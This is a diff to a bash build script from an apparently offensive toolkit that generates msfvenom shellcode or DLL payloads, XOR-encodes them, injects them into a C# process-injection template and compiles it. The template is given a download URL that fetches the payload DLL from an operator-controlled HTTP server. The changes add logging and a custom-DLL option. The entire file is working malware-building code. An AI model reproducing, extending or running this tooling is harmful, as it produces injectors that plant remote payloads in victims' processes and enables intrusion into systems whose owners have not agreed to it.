@@ -44,38 +44,64 @@ compile_injection() {
         target_build_dir="build"
     fi
     if [[ $InjectionMethod != "DllInjection" ]]; then
+        echo "Going to inject payload into $InjectionProcessName using method $InjectionMethod"
         payload=$(cat $encoded_payload_output)
         payload=$(escape_sed "$payload")
         echo  "s/\{payload\}/$payload/g" > temp.sed
         sed -i -E -f temp.sed $injection_src_dir/Program.cs
+        echo "Payload injected successfully"
     else
         sed -i -E 's/\{payload\}//g' $injection_src_dir/Program.cs
         sed -i -E 's/injector\.Inject\(payload\);//g' $injection_src_dir/Program.cs
     fi
     local DownloadUrl="http://$http_ip:$http_port/$target_build_dir/$payload_name.dll"
-    local PayloadName=$(escape_sed $payload_path)
-    DownloadUrl=$(escape_sed "$DownloadUrl")
+    local PayloadName=""
+    if [[ ! -z $payload_path ]]; then
+        PayloadName=$(escape_sed $payload_path)
+    fi
+    echo "Injection Method: $InjectionMethod"
     sed -i -E 's/\{InjectionMethod\}/'"$InjectionMethod"'/g' $injection_src_dir/Program.cs
+    echo "Injection Process Name: $InjectionProcessName"
     sed -i -E 's/\{InjectionProcessName\}/'"$InjectionProcessName"'/g' $injection_src_dir/Program.cs
+    echo "Download URL: $DownloadUrl"
+    DownloadUrl=$(escape_sed "$DownloadUrl")
     sed -i -E 's/\{DownloadUrl\}/'"$DownloadUrl"'/g' $injection_src_dir/Program.cs
+    echo "Payload Name: $PayloadName"
     sed -i -E 's/\{PayloadName\}/'"$PayloadName"'/g' $injection_src_dir/Program.cs
+    echo "Payload Type: $payload_type"
+    local payload_type=$(escape_sed "$payload_type")
     sed -i -E 's/\{PayloadType\}/'"$payload_type"'/g' $injection_src_dir/Program.cs
     build_dotnet "$injection_src_dir"    
 }
 
 create_injection_payload_shellcode() {
     prepare_msfvenom
-    payload_format=csharp
-    payload_output="shellcode.cs"
+    local payload_format=csharp
+    local payload_output="shellcode.cs"
     generate_msfvenom_payload
     encode_msfvenom_xor_csharp
     compile_injection
  }
 
 create_injection_payload_dll() {
+
+    if [[ -z $injection_payload_type ]]; then
+        injection_payload_type="msfvenom"
+    fi
+    if [[ $injection_payload_type == "msfvenom" ]]; then
+        create_injection_payload_dll_msfvenom
+    elif [[ $injection_payload_type == "custom" ]]; then
+        create_injection_payload_dll_custom "$1"
+    else
+        echo "Invalid injection payload type: $injection_payload_type"
+        return 1
+    fi
+}
+
+create_injection_payload_dll_msfvenom() {
     prepare_msfvenom
-    payload_format=dll
-    payload_output="shellcode.dll"
+    local payload_format=dll
+    local payload_output="shellcode.dll"
     if [[ -z $InjectionMethod ]]; then
         InjectionMethod="DllInjection"
     elif [[ $InjectionMethod != "DllInjection" ]]; then
@@ -84,7 +110,21 @@ create_injection_payload_dll() {
     fi
     generate_msfvenom_payload
     compile_injection
+}
 
+create_injection_payload_dll_custom() {
+    if [[ -z $InjectionMethod ]]; then
+        InjectionMethod="DllInjection"
+    elif [[ $InjectionMethod != "DllInjection" ]]; then
+        echo "Invalid method inside DLL injection: $InjectionMethod. Valid option is: DllInjection"
+        return 1
+    fi
+    local payload_output=$1
+    if [[ -z $payload_output ]]; then
+        echo "Did not provide payload output for custom DLL injection"
+        return 1
+    fi
+    compile_injection
 }
 
 create_DotNetToJScript() {
